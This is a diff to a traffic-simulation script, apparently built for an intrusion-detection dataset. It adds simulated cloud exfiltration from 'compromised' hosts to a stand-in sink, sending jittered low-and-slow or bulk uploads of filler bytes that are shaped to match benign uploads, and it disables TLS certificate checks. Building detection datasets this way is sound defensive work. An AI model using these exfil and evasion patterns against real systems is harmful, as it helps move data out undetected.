@@ -14,6 +14,9 @@
 # Env (per-host knobs, set by the launcher from the plan):
 #   REQUESTS_PER_MIN JITTER_PCT                         (benign)
 #   CHECK_IN_INTERVAL_S C2_JITTER_PCT PAYLOAD_BYTES REQUESTS_PER_CHECKIN  (tunnel)
+#   ATTACK_CLASS                                        (protocol_tunneling|exfiltration)
+#   CLOUD_UPLOAD_PORT UPLOAD_MODE UPLOAD_OBJECT_BYTES UPLOAD_INTERVAL_S UPLOAD_JITTER_PCT UPLOAD_BULK_BYTES UPLOAD_BULK_COUNT  (benign twin)
+#   CLOUD_EXFIL_PORT  EXFIL_MODE  EXFIL_OBJECT_BYTES  EXFIL_INTERVAL_S  EXFIL_JITTER_PCT  EXFIL_BULK_BYTES  EXFIL_BULK_COUNT   (exfil)
 
 set -uo pipefail
 
@@ -28,6 +31,24 @@ C2_JITTER_PCT="${C2_JITTER_PCT:-20}"
 PAYLOAD_BYTES="${PAYLOAD_BYTES:-512}"
 REQUESTS_PER_CHECKIN="${REQUESTS_PER_CHECKIN:-3}"
 SERVICE_PORT_MATCH="${SERVICE_PORT_MATCH:-0}"
+# Which attack a compromised host runs: protocol_tunneling (default) | exfiltration
+ATTACK_CLASS="${ATTACK_CLASS:-protocol_tunneling}"
+# Cloud-storage stand-in sinks (0/empty = scenario disabled). cloud_upload is the
+# benign twin (every host); cloud_exfil is the labeled exfil channel.
+CLOUD_UPLOAD_PORT="${CLOUD_UPLOAD_PORT:-0}"
+CLOUD_EXFIL_PORT="${CLOUD_EXFIL_PORT:-0}"
+UPLOAD_OBJECT_BYTES="${UPLOAD_OBJECT_BYTES:-500000}"
+UPLOAD_INTERVAL_S="${UPLOAD_INTERVAL_S:-45}"
+UPLOAD_JITTER_PCT="${UPLOAD_JITTER_PCT:-50}"
+UPLOAD_MODE="${UPLOAD_MODE:-drip}"            # drip | bulk
+UPLOAD_BULK_BYTES="${UPLOAD_BULK_BYTES:-50000000}"
+UPLOAD_BULK_COUNT="${UPLOAD_BULK_COUNT:-2}"
+EXFIL_OBJECT_BYTES="${EXFIL_OBJECT_BYTES:-500000}"
+EXFIL_INTERVAL_S="${EXFIL_INTERVAL_S:-45}"
+EXFIL_JITTER_PCT="${EXFIL_JITTER_PCT:-50}"
+EXFIL_MODE="${EXFIL_MODE:-drip}"              # drip | bulk
+EXFIL_BULK_BYTES="${EXFIL_BULK_BYTES:-50000000}"
+EXFIL_BULK_COUNT="${EXFIL_BULK_COUNT:-2}"
 
 # ── Benign browsing (background, runs for the whole capture) ─────────────────────
 benign_browse() {
@@ -136,18 +157,95 @@ print(f"beacon made {n} requests", flush=True)
 PY
 }
 
+# -- Cloud uploads (benign twin AND exfil share this loop) -----------------------
+# POST objects to a cloud-storage stand-in sink over HTTPS (service=ssl). The
+# sink acks small, so each flow is upload-asymmetric (orig_bytes >> resp_bytes)
+# like a real PUT to object storage. Two shapes, chosen per host (seeded):
+#   drip  — many mid-sized objects at a jittered interval for the whole DURATION
+#           (low-and-slow exfil / incremental sync).
+#   bulk  — a short burst of a few LARGE objects back-to-back, once, after a
+#           random offset, then idle (an archive dump / scheduled backup).
+# Benign and exfil draw from the SAME mode set and ranges (the hard reality-gap
+# setting): no single flow — and no single burst shape — gives it away. The tell
+# is per-host TOTAL volume + cadence, which per-flow features do not expose.
+upload_loop() {
+    local port="$1" mode="$2" center_bytes="$3" interval_s="$4" jitter_pct="$5" \
+          bulk_bytes="$6" bulk_count="$7" duration_s="$8"
+    C2_IP="$C2_IP" PORT="$port" MODE="$mode" CB="$center_bytes" IV="$interval_s" \
+    JIT="$jitter_pct" BB="$bulk_bytes" BC="$bulk_count" DUR="$duration_s" \
+    STOP="$STOP_FILE" python3 - <<'PY'
+import os, ssl, time, random, urllib.request, urllib.error
+host=os.environ["C2_IP"]; port=os.environ["PORT"]; mode=os.environ["MODE"]
+cb=int(os.environ["CB"]); iv=float(os.environ["IV"]); jit=float(os.environ["JIT"])/100.0
+bb=int(os.environ["BB"]); bc=int(os.environ["BC"])
+dur=float(os.environ["DUR"]); stop=os.environ["STOP"]
+base=f"https://{host}:{port}"
+sslctx=ssl.create_default_context()           # self-signed sink -> don't verify
+sslctx.check_hostname=False; sslctx.verify_mode=ssl.CERT_NONE
+
+def put(size):
+    data=b"x"*max(1024, size)
+    req=urllib.request.Request(base+f"/upload/{random.randint(1,999999)}",
+        data=data, headers={"Content-Type":"application/octet-stream"}, method="POST")
+    urllib.request.urlopen(req, timeout=120, context=sslctx).read()
+
+end=time.time()+dur; n=0
+if mode=="bulk":
+    # wait a random fraction of the window, then dump a few large archives
+    time.sleep(random.uniform(0, max(0.0, dur*0.4)))
+    for i in range(max(1, bc)):
+        if time.time()>=end or os.path.exists(stop): break
+        try:
+            put(int(bb*random.uniform(0.7, 1.3))); n+=1
+        except (urllib.error.URLError, OSError) as e:
+            print(f"upload error: {e}", flush=True)
+        time.sleep(random.uniform(0.5, 3.0))   # tight gap between archive parts
+else:
+    while time.time()<end and not os.path.exists(stop):
+        try:
+            put(int(cb*random.uniform(0.5, 1.5))); n+=1
+        except (urllib.error.URLError, OSError) as e:
+            print(f"upload error: {e}", flush=True)
+        remaining=end-time.time()
+        if remaining<=0: break
+        time.sleep(max(0.5, min(iv*(1+random.uniform(-jit,jit)), remaining)))
+print(f"upload loop ({port}, {mode}) sent {n} objects", flush=True)
+PY
+}
+
 benign_browse >>"${LOG_PREFIX}.benign.log" 2>&1 &
 bpid=$!
+
+# Benign twin: legitimate cloud uploads for the WHOLE capture, on every host
+# (incl. compromised). Only runs when the exfil scenario provides a sink.
+upid=""
+if [[ "$CLOUD_UPLOAD_PORT" != "0" ]]; then
+    upload_loop "$CLOUD_UPLOAD_PORT" "$UPLOAD_MODE" "$UPLOAD_OBJECT_BYTES" \
+        "$UPLOAD_INTERVAL_S" "$UPLOAD_JITTER_PCT" "$UPLOAD_BULK_BYTES" \
+        "$UPLOAD_BULK_COUNT" "$TOTAL_S" >>"${LOG_PREFIX}.upload.log" 2>&1 &
+    upid=$!
+fi
 
 if [[ "$ROLE" == "compromised" ]]; then
     sleep "$WARMUP_S"
     if [[ ! -e "$STOP_FILE" ]]; then
-        if [[ "$SERVICE_PORT_MATCH" == "1" ]]; then
-            http_beacon >>"${LOG_PREFIX}.tunnel.log" 2>&1   # quiet plain-HTTP C2
-        else
-            tunnel_beacons >>"${LOG_PREFIX}.tunnel.log" 2>&1  # loud chisel tunnel
-        fi
+        case "$ATTACK_CLASS" in
+            exfiltration)
+                # exfil to cloud during the attack window, on the labeled sink
+                upload_loop "$CLOUD_EXFIL_PORT" "$EXFIL_MODE" "$EXFIL_OBJECT_BYTES" \
+                    "$EXFIL_INTERVAL_S" "$EXFIL_JITTER_PCT" "$EXFIL_BULK_BYTES" \
+                    "$EXFIL_BULK_COUNT" "$ATTACK_S" >>"${LOG_PREFIX}.exfil.log" 2>&1
+                ;;
+            *)
+                if [[ "$SERVICE_PORT_MATCH" == "1" ]]; then
+                    http_beacon >>"${LOG_PREFIX}.tunnel.log" 2>&1   # quiet plain-HTTP C2
+                else
+                    tunnel_beacons >>"${LOG_PREFIX}.tunnel.log" 2>&1  # loud chisel tunnel
+                fi
+                ;;
+        esac
     fi
 fi
 
 wait "$bpid" 2>/dev/null || true
+[[ -n "$upid" ]] && wait "$upid" 2>/dev/null || true
